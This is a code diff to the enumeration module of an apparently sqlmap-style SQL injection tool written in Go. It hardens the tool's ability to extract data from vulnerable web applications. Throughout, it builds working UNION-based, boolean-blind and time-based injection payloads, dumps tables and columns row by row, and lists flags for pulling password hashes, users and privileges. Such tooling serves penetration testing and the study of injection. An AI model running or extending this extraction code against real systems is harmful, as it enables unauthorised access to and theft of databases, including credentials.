@@ -20,6 +20,7 @@ import (
 	"github.com/xqlmap/xqlmap/internal/httpx"
 	"github.com/xqlmap/xqlmap/internal/kernel"
 	"github.com/xqlmap/xqlmap/internal/logx"
+	"github.com/xqlmap/xqlmap/internal/payload"
 	"github.com/xqlmap/xqlmap/internal/target"
 )
 
@@ -141,8 +142,14 @@ func dialectFor(dbms string) dialect {
 		return dialect{"MySQL/MariaDB", "database()",
 			"SELECT group_concat(schema_name SEPARATOR ',') FROM information_schema.schemata",
 			"SELECT group_concat(table_name SEPARATOR ',') FROM information_schema.tables WHERE table_schema='%s'",
-			"SELECT group_concat(column_name SEPARATOR ',') FROM information_schema.columns WHERE table_schema='%s'",
-			func(p ...string) string { return strings.Join(p, ",0x7e,") }, 1}
+			"SELECT group_concat(column_name SEPARATOR ',') FROM information_schema.columns WHERE table_name='%[1]s' AND table_schema='%[2]s'",
+			func(p ...string) string {
+				out := make([]string, len(p))
+				for i, s := range p {
+					out[i] = "IFNULL(" + s + ",'')"
+				}
+				return "CONCAT(" + strings.Join(out, ",0x7e,") + ")"
+			}, 1}
 	}
 }
 
@@ -182,7 +189,12 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		dbms = e.Opts.DBMS
 	}
 	if dbms == "" {
-		dbms = "MySQL"
+		// No fingerprint and no --dbms: refuse rather than assume MySQL. A wrong
+		// guess does not fail loudly here, it produces an empty dump.
+		return nil, fmt.Errorf("enumeration needs a DBMS: fingerprinting did not identify one (use --dbms)")
+	}
+	if err := DialectProblem(dbms); err != nil {
+		return nil, err
 	}
 	d := dialectFor(dbms)
 	e.Log.InfoKV("enumerating", map[string]any{"dbms": d.dbms, "param": f.Param, "technique": f.Technique})
@@ -192,15 +204,26 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	if pt == nil {
 		return nil, fmt.Errorf("injection point %s disappeared", f.Param)
 	}
+	// The boundary comes from the payload detection actually confirmed, not from
+	// a default: re-injecting a second quote on top of a quoted payload breaks the
+	// statement and every oracle answer becomes "false".
+	boundary := payload.TagFor(f.Boundary)
+	if f.Boundary == "" && strings.HasPrefix(f.Payload, "NoSQLi") {
+		boundary = payload.Boundary{Prefix: "'", Comment: ""}
+	}
 
+	// Every extraction goes through the detected dialect. Passing `d.dbms` (not
+	// the raw finding) keeps MySQL/MariaDB spellings from leaking into SQLite,
+	// PostgreSQL or MSSQL oracles.
 	get := func(expr string) (string, error) {
-		if strings.Contains(f.Technique, "UNION") {
-			return e.unionExtract(ctx, *pt, expr)
+		switch {
+		case strings.Contains(f.Technique, "UNION"):
+			return e.unionExtract(ctx, *pt, d.dbms, expr, boundary)
+		case strings.Contains(f.Technique, "time"):
+			return e.blindTimed(ctx, *pt, d.dbms, expr, boundary)
+		default:
+			return e.blindValue(ctx, *pt, d.dbms, expr, boundary)
 		}
-		if strings.Contains(f.Technique, "time") {
-			return e.blindTimed(ctx, *pt, expr)
-		}
-		return e.blindValue(ctx, *pt, expr)
 	}
 
 	if name, err := get(d.current); err == nil && name != "" {
@@ -211,7 +234,10 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		scope = out.Extra["current_database"]
 	}
 	if scope == "" {
-		scope = "public"
+		// "public" is the PostgreSQL default schema; on MySQL it is a database
+		// name that does not exist and on SQLite it is ignored. Ask the dialect
+		// what it uses instead of putting a MySQL-era constant in the log line.
+		scope = defaultScope(d.dbms)
 	}
 	if e.Opts.EnumDBS || rawTruthy(e.Opts.Raw["get-dbs"]) {
 		v, err := get(query("databases", d.dbms, scope, ""))
@@ -221,8 +247,8 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		out.Databases = splitClean(v)
 		e.Log.Infof("databases: %s", strings.Join(out.Databases, ", "))
 	}
-	if e.Opts.EnumTables || e.Opts.EnumColumns || e.Opts.Dump ||
-		rawTruthy(e.Opts.Raw["get-tables"]) || rawTruthy(e.Opts.Raw["dump-all"]) ||
+	if e.Opts.EnumTables || e.Opts.EnumColumns || e.Opts.Dump || rawTruthy(e.Opts.Raw["dump-all"]) ||
+		rawTruthy(e.Opts.Raw["get-tables"]) || wantDumpAll(e.Opts) ||
 		rawTruthy(e.Opts.Raw["search"]) || rawTruthy(e.Opts.Raw["get-columns"]) {
 		v, err := get(query("tables", d.dbms, scope, ""))
 		if err != nil {
@@ -232,11 +258,31 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		e.Log.Infof("tables in %s: %s", scope, strings.Join(out.Tables, ", "))
 	}
 	if (e.Opts.EnumColumns || e.Opts.Dump) && e.Opts.Table != "" {
+		// A table name that was never seen must fail here. Without this the
+		// extractor happily reads whatever the metadata query returns for a
+		// typo (or for a nonexistent table on a loose target) and presents rows
+		// from the wrong table as if they were the ones asked for.
+		if len(out.Tables) > 0 && !containsFold(out.Tables, e.Opts.Table) {
+			return out, fmt.Errorf("-T %s: no such table (enumerated: %s)",
+				e.Opts.Table, strings.Join(out.Tables, ", "))
+		}
 		v, err := get(query("columns", d.dbms, scope, e.Opts.Table))
 		if err != nil {
 			return out, fmt.Errorf("column enumeration failed: %w", err)
 		}
 		out.Columns = splitClean(v)
+		if len(out.Columns) == 0 {
+			return out, fmt.Errorf("-T %s: the target returned no columns for this table", e.Opts.Table)
+		}
+		// -C/--col narrows the dump to the named columns, as upstream does. A
+		// column that is not in the table is a usage mistake, not an empty CSV.
+		if want := splitClean(e.Opts.Columns); len(want) > 0 {
+			selected, err := pickColumns(out.Columns, want)
+			if err != nil {
+				return out, err
+			}
+			out.Columns = selected
+		}
 		e.Log.Infof("columns in %s: %s", e.Opts.Table, strings.Join(out.Columns, ", "))
 	}
 	if rawTruthy(e.Opts.Raw["search"]) {
@@ -281,7 +327,10 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	// --dump-all: every table in the current database, dumped. This is the one
 	// flag whose whole point is to be indiscriminate, so it is implemented as
 	// exactly that rather than as a per-table loop the caller has to spell out.
-	if rawTruthy(e.Opts.Raw["dump-all"]) && !e.Opts.Dump {
+	// --dump-all is an alias of --get-dump-all upstream, and the parser folds it
+	// into the same typed field. Gating it on `!Dump` made the whole block
+	// unreachable, so `--dump-all` printed the table list and dumped nothing.
+	if wantDumpAll(e.Opts) {
 		for _, tbl := range out.Tables {
 			v, err := get(query("columns", d.dbms, scope, tbl))
 			if err != nil {
@@ -301,12 +350,24 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 			e.Log.Infof("dumped %s: %d row(s)", tbl, len(rows))
 		}
 	}
-	if e.Opts.Dump && e.Opts.Table != "" && len(out.Columns) > 0 {
+	if e.Opts.Dump && e.Opts.Table != "" {
+		// An empty column list means the metadata query answered nothing. Dumping
+		// that produces a headerless CSV that looks like "the tool found no rows",
+		// which is a lie: report the failure instead.
+		if len(out.Columns) == 0 {
+			return out, fmt.Errorf("--dump %s: no columns were returned for the table (wrong -D/-T, or the metadata query is blocked)", e.Opts.Table)
+		}
 		rows, err := e.dumpRows(ctx, *pt, d, scope, e.Opts.Table, out.Columns, get)
 		if err != nil {
 			return out, err
 		}
 		out.Rows = rows
+		// One table, explicit -T: the report must carry it, or the caller sees
+		// rows and columns with nothing saying which table they came from.
+		out.TablesDump = []TableDump{{Table: e.Opts.Table, Columns: out.Columns, Rows: rows}}
+		if len(rows) == 0 {
+			e.Log.Warnf("--dump %s: the table exists but no row could be extracted", e.Opts.Table)
+		}
 	}
 	return out, nil
 }
@@ -333,6 +394,17 @@ func pointFor(t *target.Target, f detect.Finding) *target.Point {
 	return nil
 }
 
+// containsFold reports whether list holds want, case-insensitively (SQL table
+// names are case-insensitive on MySQL and SQLite).
+func containsFold(list []string, want string) bool {
+	for _, s := range list {
+		if strings.EqualFold(strings.TrimSpace(s), strings.TrimSpace(want)) {
+			return true
+		}
+	}
+	return false
+}
+
 func splitClean(s string) []string {
 	s = strings.Trim(s, "~ ,")
 	if s == "" {
@@ -350,11 +422,11 @@ func splitClean(s string) []string {
 
 // ---------------------------------------------------------------- UNION path
 
-func (e *Enumerator) unionExtract(ctx context.Context, pt target.Point, expr string) (string, error) {
+func (e *Enumerator) unionExtract(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary) (string, error) {
 	token := fmt.Sprintf("q%x", time.Now().UnixNano()&0xffffff)
-	payload := fmt.Sprintf("%s' UNION SELECT %s,0x7e-- -", pt.Value, expr)
+	unionPayload := fmt.Sprintf("%s%s UNION SELECT %s,0x7e%s", pt.Value, b.Prefix, expr, b.Comment)
 	_ = token
-	r := e.fire(ctx, pt, payload)
+	r := e.fire(ctx, pt, unionPayload)
 	if r.Err != nil {
 		return "", r.Err
 	}
@@ -372,10 +444,10 @@ func (e *Enumerator) unionExtract(ctx context.Context, pt target.Point, expr str
 
 // ---------------------------------------------------------------- blind path
 
-func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, expr string) (string, error) {
+func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary) (string, error) {
 	// Establish the two reference shapes: "AND 1=1" (true) vs "AND 1=2" (false).
-	rt := e.fire(ctx, pt, pt.Value+"' AND 1=1-- -")
-	rf := e.fire(ctx, pt, pt.Value+"' AND 1=2-- -")
+	rt := e.fire(ctx, pt, b.Inject(pt.Value, "1=1"))
+	rf := e.fire(ctx, pt, b.Inject(pt.Value, "1=2"))
 	if rt.Err != nil || rf.Err != nil {
 		return "", fmt.Errorf("reference requests failed")
 	}
@@ -383,10 +455,23 @@ func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, expr strin
 		return "", fmt.Errorf("page does not respond to boolean predicates (no differential)")
 	}
 	refTrue, refFalse := rt.Len, rf.Len
+	// Compare the body itself first. Plenty of targets answer "ok"/"no" or
+	// "Welcome"/"Denied": same length, different page. Judging by length alone
+	// made every such oracle answer "false" and the dump came back empty.
+	answer := func(r *httpx.Response) bool {
+		switch r.Hash {
+		case rt.Hash:
+			return true
+		case rf.Hash:
+			return false
+		}
+		return abs(r.Len-refTrue) < abs(r.Len-refFalse)
+	}
 
-	bin := fmt.Sprintf("ASCII(SUBSTRING((%s),{i},1)) {op} {ch}", expr)
-	tpl := fmt.Sprintf("%s' AND (%s)-- -", pt.Value, bin)
-	res, err := kernel.BlindExtract(tpl, 0, 64, "", func(ev kernel.Event) error {
+	bin := SubstringByteTemplate(dbms, expr)
+	tpl := b.Inject(pt.Value, bin)
+	width := e.maxValueLen()
+	res, err := kernel.BlindExtract(tpl, 0, width, "", func(ev kernel.Event) error {
 		if ev.Type != "oracle" {
 			return nil
 		}
@@ -394,10 +479,7 @@ func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, expr strin
 		if r.Err != nil {
 			return fmt.Errorf("oracle: %w", r.Err)
 		}
-		// Answer by proximity to the reference shapes.
-		dTrue := abs(r.Len - refTrue)
-		dFalse := abs(r.Len - refFalse)
-		if dTrue < dFalse {
+		if answer(r) {
 			return kernel.ErrTrue
 		}
 		return nil
@@ -410,11 +492,13 @@ func (e *Enumerator) blindValue(ctx context.Context, pt target.Point, expr strin
 	return v, nil
 }
 
-func (e *Enumerator) blindTimed(ctx context.Context, pt target.Point, expr string) (string, error) {
-	bin := fmt.Sprintf("ASCII(SUBSTRING((%s),{i},1)) {op} {ch}", expr)
-	tpl := fmt.Sprintf("%s' AND IF((%s),SLEEP(1),0)-- -", pt.Value, bin)
+func (e *Enumerator) blindTimed(ctx context.Context, pt target.Point, dbms, expr string, b payload.Boundary) (string, error) {
+	bin := SubstringByteTemplate(dbms, expr)
+	// The delay is part of the boolean rather than wrapped in IF(), which is
+	// MySQL-only: a SQLite target answered every question "false" because of it.
+	tpl := b.Inject(pt.Value, fmt.Sprintf("(%s) AND (%s)", bin, delayCall(dbms)))
 	var out strings.Builder
-	res, err := kernel.BlindExtract(tpl, 0, 64, "", func(ev kernel.Event) error {
+	res, err := kernel.BlindExtract(tpl, 0, e.maxValueLen(), "", func(ev kernel.Event) error {
 		if ev.Type != "oracle" {
 			return nil
 		}
@@ -438,12 +522,37 @@ func (e *Enumerator) blindTimed(ctx context.Context, pt target.Point, expr strin
 	return out.String(), nil
 }
 
+// pickColumns keeps the requested order and rejects names the table does not
+// have, quoting the available ones so the message is actionable.
+func pickColumns(available, want []string) ([]string, error) {
+	has := make(map[string]bool, len(available))
+	for _, c := range available {
+		has[strings.ToLower(c)] = true
+	}
+	var out, missing []string
+	for _, w := range want {
+		if has[strings.ToLower(w)] {
+			out = append(out, w)
+		} else {
+			missing = append(missing, w)
+		}
+	}
+	if len(missing) > 0 {
+		return nil, fmt.Errorf("unknown column(s) %s; table has %s",
+			strings.Join(missing, ", "), strings.Join(available, ", "))
+	}
+	if len(out) == 0 {
+		return nil, fmt.Errorf("no column selected")
+	}
+	return out, nil
+}
+
 func (e *Enumerator) dumpRows(ctx context.Context, pt target.Point, d dialect, db, table string, cols []string, get func(string) (string, error)) ([][]string, error) {
 	exprs := make([]string, 0, len(cols))
 	for _, c := range cols {
 		exprs = append(exprs, c)
 	}
-	concat := d.concat(exprs...)
+	concat := ConcatExpr(d.dbms, exprs...)
 	rows := [][]string{}
 	// --dump-where narrows which rows are extracted; --limit-start/--limit-stop
 	// choose the window. Both are passed through as SQL the user wrote, which is
@@ -464,7 +573,7 @@ func (e *Enumerator) dumpRows(ctx context.Context, pt target.Point, d dialect, d
 		}
 	}
 	for i := start; i < stop; i++ {
-		q := fmt.Sprintf("SELECT %s FROM %s.%s%s LIMIT 1 OFFSET %d", concat, db, table, where, i)
+		q := fmt.Sprintf("SELECT %s FROM %s%s%s", concat, qualify(d.dbms, db, table), where, limitClause(d.dbms, i))
 		v, err := get(q)
 		if err != nil || strings.TrimSpace(v) == "" {
 			break
@@ -485,6 +594,19 @@ func (e *Enumerator) fire(ctx context.Context, pt target.Point, value string) *h
 	return e.HTTP.Do(ctx, e.Target.Method, u, body, extra)
 }
 
+// maxValueLen is how many characters a single extracted value may have. sqlmap
+// uses a per-column ceiling; a 64-byte default silently truncated every hash and
+// every text column, which is worse than a slow dump because the data looks real.
+func (e *Enumerator) maxValueLen() int {
+	const def = 4096
+	if v := strings.TrimSpace(e.Opts.Raw["max-len"]); v != "" {
+		if n, err := strconv.Atoi(v); err == nil && n > 0 {
+			return n
+		}
+	}
+	return def
+}
+
 func abs(n int) int {
 	if n < 0 {
 		return -n
@@ -495,7 +617,16 @@ func abs(n int) int {
 // query asks the Rust metadata grammar for a dialect-correct statement, falling
 // back to the compiled-in table if the kernel is unavailable.
 func query(kind, dbms, scope, table string) string {
-	if q, err := kernel.MetadataQuery(kind, dbms, scope, table); err == nil && q != "" {
+	// The kernel keys on canonical names ("mysql"), not on the display label
+	// detection reports ("MySQL/MariaDB"). Passing the label made every lookup
+	// fall through to the table below.
+	canon := canonicalDialect(dbms)
+	if canon == "" {
+		// An unknown back end gets no query at all: falling through to MySQL is
+		// how a SQLite target received information_schema SQL.
+		return ""
+	}
+	if q, err := kernel.MetadataQuery(kind, canon, scope, table); err == nil && q != "" {
 		return q
 	}
 	d := dialectFor(dbms)
@@ -505,7 +636,60 @@ func query(kind, dbms, scope, table string) string {
 	case "tables":
 		return strings.ReplaceAll(d.tables, "%s", scope)
 	case "columns":
-		return strings.ReplaceAll(d.columns, "%s", table)
+		// Both the table and the schema matter: a columns query keyed on the
+		// schema alone returns the shape of a different table.
+		q := strings.ReplaceAll(d.columns, "%[2]s", scope)
+		return strings.ReplaceAll(q, "%[1]s", table)
+	}
+	return ""
+}
+
+// Requests reports whether any enumeration was asked for through the
+// compatibility store. The scan stage must not look only at the typed fields: a
+// dozen upstream spellings (--get-tables, --dump-all, --search…) live in Raw,
+// and gating on the typed ones made those flags silently do nothing.
+func Requests(o *cli.Options) bool {
+	if o.EnumDBS || o.EnumTables || o.EnumColumns || o.Dump {
+		return true
+	}
+	for _, k := range []string{
+		"get-dbs", "dbs", "get-tables", "tables", "get-columns", "columns",
+		"dump-all", "get-dump-all", "search", "get-schema", "schema",
+		"get-count", "count", "get-users", "users", "get-password-hashes",
+		"passwords", "get-privileges", "privileges", "get-roles", "roles",
+		"get-comments", "comments", "get-statements", "statements",
+		"common-tables", "common-columns",
+	} {
+		if rawTruthy(o.Raw[k]) {
+			return true
+		}
+	}
+	return false
+}
+
+// wantDumpAll reports whether every table should be dumped. `--dump` alone
+// means "the whole database" upstream; `-T` names the one table. Treating every
+// --dump as dump-all dumped the named table twice and put it in the CSV two
+// times.
+func wantDumpAll(o *cli.Options) bool {
+	if rawTruthy(o.Raw["dump-all"]) || rawTruthy(o.Raw["get-dump-all"]) {
+		return true
+	}
+	return o.Dump && o.Table == ""
+}
+
+// defaultScope is the schema to enumerate when the current database could not be
+// read.
+func defaultScope(dbms string) string {
+	switch canonicalDialect(dbms) {
+	case "postgresql":
+		return "public"
+	case "mssql":
+		return "dbo"
+	case "sqlite":
+		return "main"
+	case "oracle":
+		return "SYSTEM"
 	}
 	return ""
 }
